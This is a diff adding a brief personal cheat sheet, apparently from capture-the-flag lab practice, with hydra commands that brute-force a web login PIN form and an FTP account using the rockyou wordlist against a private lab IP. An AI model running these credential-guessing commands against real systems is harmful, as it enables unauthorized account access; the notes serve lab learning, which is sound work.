@@ -1,0 +1,11 @@
+Web Login Bruteforce
+	>get help with burpsuite dependes on web results["/login.php:user=^USER^&pin=^PASS^:Invalid PIN"]
+		-hydra -l user -P pin_codes.txt http-post-form "/login.php:user=^USER^&pin=^PASS^:Invalid PIN" -V
+	>if u want to get any result use after :F=Try again
+FTP Bruteforce
+	>hydra -l jenny -P /usr/share/wordlists/rockyou.txt ftp://10.10.244.153 
+
+
+
+
+
